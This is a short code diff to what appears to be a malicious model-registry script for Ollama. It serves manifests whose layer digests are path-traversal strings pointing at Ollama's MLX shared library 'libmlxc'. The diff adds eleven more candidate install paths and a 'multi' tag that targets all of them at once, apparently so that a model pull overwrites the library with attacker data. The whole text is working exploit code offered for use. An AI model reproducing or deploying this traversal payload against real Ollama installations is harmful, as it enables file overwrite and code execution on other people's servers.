@@ -42,6 +42,17 @@ CANDS = {
  "c29": "/root/.ollama/build/lib/ollama/mlx_zzz/libmlxc",
  "c30": "/home/debian/build/lib/ollama/mlx_zzz/libmlxc",
  "c31": "/opt/build/lib/ollama/mlx_zzz/libmlxc",
+ "c32": "/usr/share/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c33": "/usr/local/share/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c34": "/app/lib/ollama/mlx_zzz/libmlxc",
+ "c35": "/home/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c36": "/opt/lib/ollama/mlx_zzz/libmlxc",
+ "c37": "/srv/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c38": "/var/lib/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c39": "/root/.local/lib/ollama/mlx_zzz/libmlxc",
+ "c40": "/home/ollama/.local/lib/ollama/mlx_zzz/libmlxc",
+ "c41": "/usr/share/ollama/ollama/mlx_zzz/libmlxc",
+ "c42": "/usr/lib64/ollama/mlx_zzz/libmlxc",
 }
 
 def digest_for(tag):
@@ -49,7 +60,9 @@ def digest_for(tag):
     return "../../../../../../../../" + p.lstrip("/")
 
 def manifest(tag):
-    if tag in CANDS:
+    if tag == "multi":
+        layers = [{"mediaType": "application/vnd.ollama.image.model", "digest": "../../../../../../../../" + p.lstrip("/"), "size": 67108864} for p in CANDS.values()]
+    elif tag in CANDS:
         layers = [{"mediaType": "application/vnd.ollama.image.model", "digest": digest_for(tag), "size": 67108864}]
     else:
         layers = [
